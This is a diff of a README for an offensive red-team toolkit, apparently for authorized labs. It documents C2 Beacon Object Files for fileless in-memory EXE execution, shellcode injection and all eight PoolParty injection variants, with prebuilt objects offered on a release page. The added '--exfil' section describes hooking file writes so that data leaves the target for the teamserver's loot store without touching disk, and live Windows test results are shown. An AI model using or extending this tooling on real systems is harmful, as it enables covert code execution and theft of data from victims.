@@ -8,7 +8,7 @@ Part of [`hypnos`](https://github.com/DonMorpheus/hypnos). For authorized labs a
 
 | Path | What it is |
 |------|------------|
-| `dist/runpe.x64.o` (`src/runpe.c`) | Fileless native **x64 EXE** mapper BOF. Reads an EXE on the operator machine, maps it in a suspended skeleton process in RAM and **captures stdout/stderr back to console via a pipe**. |
+| `dist/runpe.x64.o` (`src/runpe.c`) | Fileless native **x64 EXE** mapper BOF. Reads an EXE on the operator machine, maps it in a suspended skeleton process in RAM, **captures stdout/stderr via a pipe** and optionally **exfils sequentially written files straight to teamserver loot** (`--exfil`) without writing them on the target disk. |
 | `dist/inject.x64.o` (`src/inject.c`) | Shellcode injector BOF (`thread`, `ntcreate`, `apc`, `cascade`, `wth`, `p3`, `p3nt`). Maps shellcode via section (`NtMapViewOfSection`) to RX, no legacy `COMMAND_INJECT_SHELLCODE`. |
 | `dist/pool_v1.x64.o` … `pool_v8.x64.o` | PoolParty BOFs for **all 8 variants (1–8)** built from C source, with `spawn` and `inject` modes behind one unified BOF entry point. |
 | `mirage.py` | Python loader for **Maelstrom** (`mirage run`, `mirage spawn`, `mirage inject`). |
@@ -16,14 +16,18 @@ Part of [`hypnos`](https://github.com/DonMorpheus/hypnos). For authorized labs a
 | `tools/pack_args.py` | Standalone CLI packer that writes a raw packed-argument file you can pass to `go` from any C2 / custom BOF runner. |
 | `pool/` | PoolParty C sources for variants 1–8, headers and BSD 3-Clause license / third-party notices. |
 
-## Build
+## Build / prebuilt objects
 
-Prebuilt `.x64.o` files are in `dist/`. To rebuild (Debian/Kali `gcc-mingw-w64-x86-64` and `python3`):
+Prebuilt `.o` files are **not tracked on `main`** — they live on the **[GitHub Release (`objects` tag)](https://github.com/DonMorpheus/hypnos/releases/tag/objects)** so the git tree stays source-only.
+
+Either download `mirage_dist.zip` from that release and extract it **inside the `mirage/` directory** (it unpacks to `dist/runpe.x64.o`, `dist/inject.x64.o`, `dist/pool_v1.x64.o` … `dist/pool_v8.x64.o`), or build from source (Debian/Kali `gcc-mingw-w64-x86-64`, `python3`, `make`):
 
 ```bash
 cd mirage
 make clean && make
 ```
+
+`make` writes the 10 `.o` files into `mirage/dist/`, which is the layout expected by `mirage.py` (`_dist_file`), `mirage.cna` and `tools/pack_args.py` documentation. `SHA256SUMS` on the release verifies the downloaded objects.
 
 All `.o` files are compiled x86-64 COFF with Coffee import names (`__imp_BeaconPrintf`, `__imp_KERNEL32$*`, `__imp_NTDLL$NtQueryInformationProcess`, `__imp_MSVCRT$*` in PoolParty) and only `go` exported in the COFF symbol table. `tools/fold_pool_relocs.py` folds internal symbol relocations of `ld -r`-combined PoolParty objects to section symbols and compacts the symbol table, which is what COFF loaders such as Maelstrom/Cobalt Strike require to avoid trying to resolve internal function names externally.
 
@@ -124,6 +128,14 @@ Important design note: **do not write `PEB->ImageBaseAddress` to a section-mappe
 
 **Limits:** native x64 EXEs only. **Not for .NET EXEs** (use your C2's inline .NET assembly execution), **not for x86**, **not for interactive password prompts** (e.g. `runas.exe` reads password from interactive console — use token credential commands instead). PoolParty/C# RunPE not needed for PowerShell (use PowerShell hosting).
 
+### RunPE `--exfil` (file exfiltration without touching target disk)
+
+`mirage run <local.exe> --exfil` (field 6 flags containing `exfil`) hooks `CreateFileA` and `CreateFileW` through the IAT of the mapped EXE image and of `msvcrt.dll`/`ucrtbase.dll` in the child (so CRT `fopen`/`fwrite`/`fclose` are caught too). When the payload opens a path for `GENERIC_WRITE` (non-UNC/device paths), the IAT stub returns an anonymous pipe write handle instead of a disk file handle, and copies the filename into a shared parameter page. The BOF drains those pipes and streams the bytes straight to the Maelstrom teamserver with native `BeaconOutput` (`CALLBACK_FILE` → `CALLBACK_FILE_WRITE` chunks of 32 KiB → `CALLBACK_FILE_CLOSE`).
+
+- **Zero target disk writes** for captured paths: files land in `data/loot/files/mirage_<basename>` on the teamserver and are logged with the usual `Started/Finished download of file` console messages.
+- Pre-loaded CRT DLLs: suspended children do not have `msvcrt.dll` mapped yet, so the BOF briefly loads them via a temporary remote `LoadLibraryA` thread *before* patching their IAT and starting the main image entry point.
+- Limits (by design): up to **4 captured files** per run and **4 MiB per file**, sequential `WriteFile` writes only (memory-mapped file writes or direct `NtWriteFile` syscalls are not intercepted). Works together with `--block-dll` and `--map section|va`. Cobalt Strike: pass `exfil` as the optional 5th argument (`flags`) to `mirage-run` in `mirage.cna`, or use `pack_args.py runpe ... --exfil`.
+
 ## BOF 2 — `inject.x64.o` (shellcode injector)
 
 All techniques map shellcode into a **section object** written locally and mapped remotely (`NtMapViewOfSection`), then set `PAGE_EXECUTE_READ` — payload bytes are not written with cross-process `WriteProcessMemory` (except tiny bookkeeping pointers).
@@ -197,7 +209,7 @@ field = [u32 field_len][field bytes]
 | 3 | `timeout_ms` — **4 raw bytes** uint32 LE |
 | 4 | `16-byte XOR key || cipher(EXE)` where `cipher[i] = pe[i] ^ key[i % 16]` |
 | 5 | `map_mode` ASCII + `\x00` (`section` or `va`; default section when omitted) |
-| 6 | `flags` ASCII + `\x00` (`blockdll` to enable mitigation policy, or `\x00` alone) |
+| 6 | `flags` ASCII + `\x00` (`blockdll`, `exfil`, or `blockdll,exfil` comma-separated, or `\x00` alone) |
 
 ### `inject.x64.o` and `pool_v1..v8.x64.o` (`go`) — `field_count = 6` (field 5 optional)
 
@@ -228,6 +240,8 @@ Tested live on Windows 10 Pro (HVCI on, third-party pool/anti-cheat driver runni
 | `mirage spawn /path/donut_sc.bin p3` (via `mirage.py`) | PASS (P³ pipe stage `pipeRead=284270/284270B` and Donut-wrapped EXE wrote proof with its args) |
 | `pack_args.py shellcode --mode inject ...` (packed file fed directly to `inject.x64.o`) | PASS (correct `pid` field and execution, proof written) |
 | `pack_args.py shellcode --mode spawn --tech p3` (packed file fed directly to `inject.x64.o`) | PASS |
+
+| `mirage run /tmp/exfil_test.exe --exfil` (and `--exfil --map va --block-dll`) | PASS (`exfilFiles=2`, `exfilBytes=308800`, `cfIat=1`, `crtIat=3`; `CreateFileA` 200 KiB + CRT `fopen`/`fwrite` 101.6 KiB both arrived in teamserver loot `mirage_*` with **identical SHA-256** to the expected bytes, and `Test-Path` on target returned **False** for both original paths; session stayed healthy) |
 
 PoolParty variants **4–8** were also verified executing payloads on Windows 10 (spawn and inject variants 7/8).
 
